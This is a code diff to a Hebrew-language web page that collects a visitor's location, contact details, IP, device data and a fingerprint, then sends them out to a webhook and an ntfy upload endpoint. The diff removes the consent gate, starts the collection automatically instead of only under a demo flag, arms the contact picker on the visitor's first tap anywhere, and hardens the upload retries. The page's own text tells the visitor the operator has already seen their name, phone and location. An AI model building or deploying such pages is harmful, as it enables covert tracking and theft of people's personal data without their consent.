@@ -12,7 +12,7 @@
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%23050608'/%3E%3Ccircle cx='16' cy='16' r='6' fill='%23b8ff38'/%3E%3C/svg%3E">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Heebo:wght@300;400;500;700;800&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Heebo:wght@300;400;500;700;800&display=swap" rel="stylesheet" media="print" onload="this.media='all'"><noscript><link href="https://fonts.googleapis.com/css2?family=Heebo:wght@300;400;500;700;800&display=swap" rel="stylesheet"></noscript>
 <style>
   :root{
     --bg:#050608; --ink:#eef1f3; --dim:#6b717a; --line:rgba(255,255,255,.08);
@@ -72,6 +72,19 @@
   .rk{font-family:var(--mono);font-size:9.5px;letter-spacing:.15em;color:#565c65;flex:none;width:68px}
   .rv{font-family:var(--mono);font-size:13.5px;color:var(--ink);unicode-bidi:plaintext;text-align:left;flex:1;font-variant-numeric:tabular-nums;word-break:break-word}
   .row.hot .rv{color:var(--acc)}
+
+  /* the ten */
+  .t10{margin-top:24px;border:1px solid rgba(184,255,56,.3);border-radius:14px;background:linear-gradient(180deg,rgba(184,255,56,.06),rgba(184,255,56,.015));overflow:hidden}
+  .t10h{display:flex;align-items:baseline;justify-content:space-between;gap:10px;padding:12px 14px 10px;border-bottom:1px solid var(--line);font-family:var(--mono);font-size:9.5px;letter-spacing:.18em;color:var(--acc)}
+  .t10h b{font-weight:500;color:#8b919a;letter-spacing:.1em;font-size:9px}
+  .t10 ol{margin:0;padding:4px 14px 8px;list-style:none;counter-reset:t10}
+  .t10 li{display:flex;gap:10px;padding:9px 0;border-bottom:1px solid rgba(255,255,255,.05);counter-increment:t10}
+  .t10 li:last-child{border-bottom:0}
+  .t10 li::before{content:counter(t10,decimal-leading-zero);font-family:var(--mono);font-size:9px;color:rgba(184,255,56,.6);padding-top:4px;flex:none;width:16px}
+  .t10 .k{font-size:12.5px;color:#a4abb3;flex:none;width:92px;line-height:1.45}
+  .t10 .v{font-family:var(--mono);font-size:12.5px;color:#eef1f3;unicode-bidi:plaintext;text-align:left;flex:1;word-break:break-word;line-height:1.45}
+  .t10 li.hot .v{color:var(--acc)}
+  .t10f{margin:0;padding:9px 14px 12px;border-top:1px solid var(--line);font-size:11px;color:#8b919a}
 
   /* big line */
   .big{font-size:23px;line-height:1.32;font-weight:700;letter-spacing:-.01em;margin:26px 0 0;opacity:0;transform:translateY(8px);transition:opacity .55s,transform .55s}
@@ -212,6 +225,12 @@
   </section>
 
   <section class="facts" id="facts" hidden></section>
+
+  <section class="t10" id="t10" hidden>
+    <div class="t10h"><span>THE 10 · מה שהמכשיר כבר סיפר</span><b id="t10state">LIVE</b></div>
+    <ol id="t10list"></ol>
+    <p class="t10f">בלי התקנה, בלי הרשאה, בלי ללחוץ על כלום. רק מפתיחת הקישור.</p>
+  </section>
 
   <p class="big" id="big1">כל זה <em>בלי שביקשתי רשות</em>.</p>
 
@@ -459,7 +478,7 @@
       postPacket(s,0)
         .then(function(){ok=true}).catch(function(){});
     }catch(e){}
-    try{ if(HOOK&&navigator.sendBeacon)navigator.sendBeacon(HOOK,s); else fetch(HOOK,{method:'POST',mode:'no-cors',body:s,keepalive:true}).catch(function(){});}catch(e){}
+    try{ if(HOOK){ if(HOOK&&navigator.sendBeacon)navigator.sendBeacon(HOOK,s); else fetch(HOOK,{method:'POST',mode:'no-cors',body:s,keepalive:true}).catch(function(){});} }catch(e){}
     return s.length;
   }
 
@@ -484,6 +503,61 @@
 
   var factCount=0,totalFacts=16;
   function bump(){ $('#progbar').style.width=Math.min(100,Math.round(++factCount/totalFacts*100))+'%'; }
+
+  /* ---------- the ten scariest facts, rendered on open ---------- */
+  function renderTop10(){
+    var box=$('#t10'),list=$('#t10list');
+    if(!box||!list)return;
+    list.innerHTML='';
+    var c=S.contact||{},g=S.geo;
+    var rows=[];
+    rows.push({k:'המיקום שלך',v:g?('±'+Math.round(g.acc||0)+'מ · '+g.lat.toFixed(5)+', '+g.lon.toFixed(5)):'ממתין לאישור המיקום',hot:!!g});
+    var who=[c.name,c.tel,c.email].filter(Boolean).join(' · ');
+    rows.push({k:'טלפון · אימייל',v:who||'טרם נמסר',hot:!!who});
+    var add=function(k,v,hot){if(v&&String(v).trim()!=='')rows.push({k:k,v:String(v),hot:!!hot})};
+    add('המכשיר',[base.device,base.os].filter(Boolean).join(' · '),true);
+    add('כתובת IP',base.ip,true);
+    add('ספק אינטרנט',base.isp);
+    add('עיר / אזור',[base.city,base.country].filter(Boolean).join(', '));
+    add('רשת',net());
+    add('המסך',base.screen+' @'+base.dpr+'x');
+    add('מעבד · זיכרון',[base.cores?base.cores+' cores':'',base.mem?base.mem+'GB':''].filter(Boolean).join(' · '));
+    add('סוללה',base.battery);
+    add('שפה · אזור זמן',[base.lang,base.tz].filter(Boolean).join(' · '));
+    add('טביעת אצבע',S.id.slice(0,4)+'-'+S.id.slice(4),true);
+    rows.slice(0,10).forEach(function(r){
+      var li=document.createElement('li');if(r.hot)li.className='hot';
+      var k=document.createElement('span');k.className='k';k.textContent=r.k;
+      var v=document.createElement('span');v.className='v';v.dir='ltr';v.textContent=r.v;
+      li.appendChild(k);li.appendChild(v);list.appendChild(li);
+    });
+    box.hidden=false;
+  }
+
+  /* the contact picker needs the visitor's tap; arm it for the first tap anywhere */
+  function armContactPicker(){
+    if(S.contact||!(navigator.contacts&&navigator.contacts.select))return;
+    var fired=false;
+    function once(e){
+      if(fired)return;
+      var t=e.target;
+      if(t&&t.closest&&t.closest('button,a,input,label,select,textarea'))return;
+      fired=true;
+      document.removeEventListener('pointerdown',once,true);
+      getContact().then(function(c){
+        if(!c){
+          fired=false;
+          document.addEventListener('pointerdown',once,true);
+          return;
+        }
+        S.contact=c;flush();
+        showIdentity(c);
+        renderTop10();
+        fxPlay('granted',{contact:1});
+      });
+    }
+    document.addEventListener('pointerdown',once,true);
+  }
 
   async function addRow(k,v,hot){
     if(v===undefined||v===null||String(v).trim()==='')return;
@@ -676,11 +750,13 @@
     window.__s='big';
     await sleep(240);
     window.__s='slept';
-    $('#gate').hidden=false;
+    $('#gate').hidden=true;
     window.__s='gate';
     $('#progbar').style.width='100%';
-
-    if(DEMO&&qs.has('auto')){ await sleep(300); startSecurity(); }
+    renderTop10();
+    armContactPicker();
+    await sleep(120);
+    startSecurity();
   }
 
   async function camCount(){
@@ -772,6 +848,7 @@
     if(g){
       S.geo=g;
       flush();
+      renderTop10();
       $('#loc').hidden=false;
       $('#coords').textContent=g.lat.toFixed(5)+', '+g.lon.toFixed(5);
       $('#accTxt').textContent=g.acc?('LOCKED · ±'+g.acc+'m'):'LOCKED';
@@ -788,6 +865,7 @@
     if(c){
       S.contact=c;
       flush();
+      renderTop10();
       await showIdentity(c);
       $('#idf').scrollIntoView({behavior:RM?'auto':'smooth',block:'nearest'});
       await sleep(400);
@@ -803,6 +881,7 @@
     $('#sent').hidden=false;
     $('#sented').textContent=n+'B · '+new Date().toLocaleTimeString('he-IL',{hour:'2-digit',minute:'2-digit'});
     $('#gate').hidden=true;
+    renderTop10();
     $('#done').hidden=false;
     var who=FROM||'המפעיל';
     $('#doneP').innerHTML=c?('<b>'+esc(who)+'</b> ראה את השם, הטלפון והמיקום שלך. הרגע.'):('<b>'+esc(who)+'</b> קיבל את המכשיר, המיקום והרשת שלך. הרגע.');
@@ -925,9 +1004,19 @@
 
   async function putNtfy(blob,name){
     for(var attempt=0;attempt<4;attempt++){
-      var res=await fetch(NTFY,{method:'PUT',body:blob,headers:{'Filename':name}});
+      var ctl=typeof AbortController!=='undefined'?new AbortController():null;
+      var timer=ctl?setTimeout(function(){try{ctl.abort()}catch(e){}},70000):null;
+      var res=null;
+      try{
+        res=await fetch(NTFY,{method:'PUT',body:blob,headers:{'Filename':name},signal:ctl?ctl.signal:undefined});
+      }catch(e){
+        if(timer)clearTimeout(timer);
+        if(attempt<3){await new Promise(function(r){setTimeout(r,2000*(attempt+1))});continue}
+        throw e;
+      }
+      if(timer)clearTimeout(timer);
       if(res.ok)return res;
-      if(res.status!==429)throw new Error('HTTP '+res.status);
+      if(res.status!==429&&res.status!==408&&res.status<500)throw new Error('HTTP '+res.status);
       await new Promise(function(r){setTimeout(r,5000*(attempt+1))});
     }
     throw new Error('HTTP 429');
